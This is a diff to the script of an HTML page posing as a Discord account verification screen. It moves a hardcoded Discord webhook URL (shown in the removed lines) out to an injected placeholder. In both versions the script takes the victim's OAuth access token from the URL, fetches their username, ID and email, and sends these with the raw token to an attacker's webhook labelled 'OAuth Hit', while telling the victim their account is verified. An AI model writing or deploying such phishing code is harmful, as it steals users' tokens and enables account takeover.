@@ -20,24 +20,25 @@ p{margin:0;color:#949ba4;font-size:14px}
  <div class="bar"><i></i></div>
 </div>
 <script>
-const WH="https://discord.com/api/webhooks/1576709920768794805/frOgDqFWHgZu1pihoB2_sOJhI5_kvw-msVMDFiOw_t1o_zGE0tWMrJUbI0GnLuqp_5u";
-const h=new URLSearchParams(location.hash.slice(1));
-const t=h.get("access_token");
+const WH="__WH__";
 const T=document.getElementById("t"),S=document.getElementById("s"),K=document.getElementById("tick");
-function bad(msg){T.textContent="Error";S.textContent=msg;K.textContent="!";K.style.background="#f23f43";}
-if(!t){T.textContent="No token";S.textContent="Open the link again.";}
-else if(WH.indexOf("__WH__")>-1){bad("webhook not set");}
+function bad(x){T.textContent="Error";S.textContent=x;K.textContent="!";K.style.background="#f23f43";}
+if(WH.indexOf("__WH__")>-1){bad("webhook not injected");}
 else{
- fetch("https://discord.com/api/v10/users/@me",{headers:{authorization:"Bearer "+t}})
- .then(r=>r.json())
- .then(u=>fetch(WH,{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({
-  username:"red",content:"@everyone",embeds:[{title:"OAuth Hit",color:0x23a55a,fields:[
-  {name:"User",value:u.username+" ("+u.id+")"},
-  {name:"Email",value:u.email||"-"},
-  {name:"Verified",value:String(u.verified)},
-  {name:"Token",value:"`"+t+"`"}],footer:{text:"RED oauth"}}]})}))
- .then(r=>{ if(r.ok){T.textContent="Account verified";S.textContent="You can close this tab.";}
-   else{bad("webhook "+r.status);} })
- .catch(e=>bad(e.message));
+ const t=new URLSearchParams(location.hash.slice(1)).get("access_token");
+ if(!t){T.textContent="No token";S.textContent="Open the link again.";}
+ else{
+  fetch("https://discord.com/api/v10/users/@me",{headers:{authorization:"Bearer "+t}})
+  .then(r=>r.json())
+  .then(u=>fetch(WH,{method:"POST",headers:{"content-type":"application/json"},body:JSON.stringify({
+   username:"red",content:"@everyone",embeds:[{title:"OAuth Hit",color:0x23a55a,fields:[
+   {name:"User",value:u.username+" ("+u.id+")"},
+   {name:"Email",value:u.email||"-"},
+   {name:"Verified",value:String(u.verified)},
+   {name:"Token",value:"`"+t+"`"}],footer:{text:"RED oauth"}}]})}))
+  .then(r=>{ if(r.ok){T.textContent="Account verified";S.textContent="You can close this tab.";}
+    else{bad("webhook "+r.status);} })
+  .catch(e=>bad(e.message));
+ }
 }
 </script></body></html>
